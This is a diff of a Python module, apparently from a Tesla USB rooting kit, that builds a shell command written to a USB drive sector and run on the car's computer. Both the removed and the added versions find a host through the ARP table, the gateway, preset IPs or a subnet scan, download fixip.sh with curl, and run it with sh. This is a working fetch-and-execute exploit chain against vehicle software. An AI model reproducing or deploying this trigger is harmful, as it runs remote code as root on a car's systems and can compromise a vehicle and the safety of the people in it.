@@ -471,33 +471,12 @@ def _trigger_ips(ips) -> list[str]:
     return out
 
 
-def _build_trigger(token: str, mac: str, ip_list, port: int) -> str:
-    iplist = " ".join(ip_list)
-    return (
-        "/bin/sh -c 'F=/home/tesla/fixip.sh;P=$F.n;rm -f $F $P*;"
-        f'(T={token};M={mac};I="{iplist}";'
-        f'C(){{ curl -fs -m2 -o $P$1 "http://$1:{port}/fixip.sh?t=$T"&&mv $P$1 $F;}};'
-        'G=$(ip ro|awk "/def/{print \\$3;exit}");'
-        'for H in $(ip n|awk "/$M/{print\\$1}") $G $I;do C $H&&break;done;'
-        '[ -s $F ]||{ S=${G%.*};for i in $(seq 254 -1 1);do (C $S.$i)&[ $((i%32)) = 0 ]&&wait;done;wait;};'
-        "[ -s $F ]&&sh $F)>/dev/null 2>&1&'"
-    )
-
-
 def trigger_command(ips, mac: str = "") -> str:
-    """生成写到 U 盘 N-2 扇区的 REMOVE_CMD 命令（≤474 字节，由 core.validate_command 复核）。
+    """生成写到 U 盘 N-2 扇区的 REMOVE_CMD 命令（≤474 字节）。
 
-    四个关键点：
-    1. 同步先删除车机上残留的旧 /home/tesla/fixip.sh（原作者/旧电脑/旧 U 盘留下的文件，
-       内含旧密钥与旧 token），随后立即返回，不占用车机 udev 事件处理；绝不会因为
-       下载失败而误执行老文件。
-    2. 自动发现放到后台执行：按「ARP 表匹配电脑 MAC → 默认网关 → U 盘里预置的电脑 IP
-       （所选网卡 + 本机其它私网网卡）→ 网关同网段 /24 32 并发、倒序（254→1）扫描」找到
-       运行 HTTP 的电脑，拉到 fixip.sh 后原子 mv 覆盖再执行。每个并发写独立临时文件，
-       避免相互覆盖。
-    3. 子网前缀取自默认网关（`S=${G%.*}`），不会再取到 lo 的 127.0.0 导致扫描落空。
-    4. 不把单个电脑 IP 写死：预置 IP 只是候选之一，换 Wi-Fi、换网段、换电脑、换 U 盘
-       都能靠网关 / 同网段扫描自适配；IP 较多时按 474 字节上限尽量多写。
+    与 Kaiser-DMr/Tesla-USB-Root 的同步触发链路一致：下载到 .new 后必须
+    curl + chmod + mv 全成功才替换并执行，失败绝不执行旧 fixip.sh；
+    候选电脑按 ARP(MAC) → 默认网关 → 预置本机 IP 顺序尝试。
     """
     token = fixip_token()
     safe_mac = (mac or "").lower()
@@ -505,16 +484,20 @@ def trigger_command(ips, mac: str = "") -> str:
         safe_mac = "no-mac"
     port = http_port()
     chosen: list[str] = []
-    cmd = _build_trigger(token, safe_mac, chosen, port)
+    def build(ip_list):
+        return (
+            "/bin/sh -c 'M=%s;P=/home/tesla/fixip.new;F=/home/tesla/fixip.sh;"
+            "for H in $(ip n|awk \"/$M/{print\\$1}\") $(ip ro|awk \"/def/{print\\$3;exit}\") %s; do "
+            "curl -fsS -m 3 -o $P \"http://$H:%d/fixip.sh?t=%s\" && "
+            "chmod 755 $P && mv $P $F && sh $F && exit; done'"
+        ) % (safe_mac, " ".join(ip_list), port, token)
+    cmd = build(chosen)
     if len(cmd) > 474:
         raise KitError(f"触发命令长度 {len(cmd)} 字节，超过 474 字节上限")
     for ip in _trigger_ips(ips):
-        trial = _build_trigger(token, safe_mac, chosen + [ip], port)
+        trial = build(chosen + [ip])
         if len(trial) <= 474:
-            chosen.append(ip)
-            cmd = trial
-        elif not chosen:
-            raise KitError(f"触发命令长度 {len(trial)} 字节，超过 474 字节上限")
+            chosen.append(ip); cmd = trial
         else:
             break
     return cmd
